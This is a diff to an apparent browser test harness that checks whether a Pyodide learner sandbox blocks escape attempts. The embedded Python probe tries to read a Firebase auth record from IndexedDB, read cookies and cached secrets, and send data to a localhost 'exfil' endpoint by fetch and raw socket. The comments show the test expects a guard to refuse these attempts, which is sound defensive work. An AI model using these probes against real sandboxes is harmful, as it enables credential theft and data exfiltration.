@@ -14,46 +14,51 @@ window.seedState = async () => {
   const c = await caches.open('synthetic-cache'); await c.put('/x', new Response('CACHE-SECRET'));
   await fetch('/');
 };
+// Learner-level probe, written for the approved SYNCHRONOUS execution contract (P2A-101: no top-level await, no
+// asyncio.run). Each of the eight original capabilities is attempted exactly as learner code can attempt it today
+// (through the JS bridge, which the P2A-093 guard is expected to refuse), plus the pure-Python network routes a
+// learner can reach without the bridge. The browser boundary itself is probed separately, directly in the sandbox
+// realm, by the spec (REALM_PROBE), so its assurance no longer depends on Python reaching the bridge.
 window.PROBE_SRC = `
-import js, json, asyncio
-from pyodide.ffi import to_js, create_proxy
+import json
 out = {}
-async def t(name, coro):
+def t(name, fn):
     try:
-        # A CSP-blocked fetch REJECTS in Chromium/Firefox but stays pending forever in WebKit; either way no data is
-        # returned. The timeout turns "pending forever" into an explicit BLOCKED result instead of hanging the run.
-        out[name] = await asyncio.wait_for(coro, 6)
-    except Exception as e:
+        out[name] = fn()
+    except BaseException as e:
         out[name] = 'BLOCKED/ERR: ' + type(e).__name__ + ': ' + str(e)[:90]
-async def same_origin_api():
-    r = await js.fetch('http://localhost:4173/api/whoami', to_js({'credentials': 'include'}, dict_converter=js.Object.fromEntries))
-    return await r.text()
-async def exfil():
-    r = await js.fetch('http://localhost:4174/exfil?stolen=hello', to_js({'mode': 'no-cors'}, dict_converter=js.Object.fromEntries))
-    return 'request sent, type=' + str(r.type)
-async def idb_read():
-    import asyncio
-    fut = asyncio.get_event_loop().create_future()
-    req = js.indexedDB.open('firebaseLocalStorageDb')
-    def ok(ev):
-        g = req.result.transaction('firebaseLocalStorage').objectStore('firebaseLocalStorage').getAll()
-        g.onsuccess = create_proxy(lambda e: fut.set_result(js.JSON.stringify(g.result)))
-    req.onsuccess = create_proxy(ok)
-    req.onerror = create_proxy(lambda e: fut.set_exception(Exception('idb error')))
-    return await asyncio.wait_for(fut, 3)
-async def cache_read():
-    c = await js.caches.open('synthetic-cache'); r = await c.match('http://localhost:4173/x'); return await r.text()
-async def ws():
-    s = js.WebSocket.new('ws://localhost:4174/'); return 'WebSocket created readyState=' + str(s.readyState)
-async def xhr_sync():
-    x = js.XMLHttpRequest.new(); x.open('GET', 'http://localhost:4173/api/whoami', False); x.send(); return x.responseText
-async def cookie():
-    return 'document.cookie visible: ' + str(js.document.cookie) if hasattr(js, 'document') else 'no document in worker'
-async def dyn_import():
-    r = await js.eval("import('http://localhost:4174/x.js').then(()=> 'dynamic import resolved').catch(e=> 'dynamic import: '+e.name)")
-    return str(r)
-for name, fn in [('same_origin_api_with_cookie', same_origin_api), ('cross_origin_exfil', exfil), ('indexedDB_read_auth_record', idb_read), ('cache_read', cache_read), ('websocket', ws), ('xhr_sync_same_origin', xhr_sync), ('document_cookie', cookie), ('dynamic_import', dyn_import)]:
-    await t(name, fn())
+def _js():
+    import js
+    return js
+def same_origin_api():
+    x = _js().XMLHttpRequest.new(); x.open('GET', 'http://localhost:4173/api/whoami', False); x.withCredentials = True; x.send(); return x.responseText
+def exfil():
+    r = _js().fetch('http://localhost:4174/exfil?stolen=hello'); return 'request started: ' + str(r)
+def idb_read():
+    return 'indexedDB.open returned ' + str(_js().indexedDB.open('firebaseLocalStorageDb'))
+def cache_read():
+    return 'caches.open returned ' + str(_js().caches.open('synthetic-cache'))
+def ws():
+    s = _js().WebSocket.new('ws://localhost:4174/'); return 'WebSocket created readyState=' + str(s.readyState)
+def xhr_sync():
+    x = _js().XMLHttpRequest.new(); x.open('GET', 'http://localhost:4173/api/whoami', False); x.send(); return x.responseText
+def cookie():
+    j = _js(); return 'document.cookie visible: ' + str(j.document.cookie) if hasattr(j, 'document') else 'no document in worker'
+def dyn_import():
+    return str(_js().eval("import('http://localhost:4174/x.js')"))
+def py_urllib():
+    import urllib.request
+    return urllib.request.urlopen('http://localhost:4173/api/whoami', timeout=5).read().decode()[:200]
+def py_open_url():
+    from pyodide.http import open_url
+    return open_url('http://localhost:4173/api/whoami').read()[:200]
+def py_socket():
+    import socket
+    s = socket.create_connection(('localhost', 4174), 3)
+    s.sendall(b'GET /exfil?stolen=socket HTTP/1.0\\r\\n\\r\\n')
+    return s.recv(200).decode(errors='replace')
+for name, fn in [('same_origin_api_with_cookie', same_origin_api), ('cross_origin_exfil', exfil), ('indexedDB_read_auth_record', idb_read), ('cache_read', cache_read), ('websocket', ws), ('xhr_sync_same_origin', xhr_sync), ('document_cookie', cookie), ('dynamic_import', dyn_import), ('python_urllib_same_origin', py_urllib), ('python_pyodide_open_url', py_open_url), ('python_socket_exfil', py_socket)]:
+    t(name, fn)
 print(json.dumps(out))
 `;
 </script>
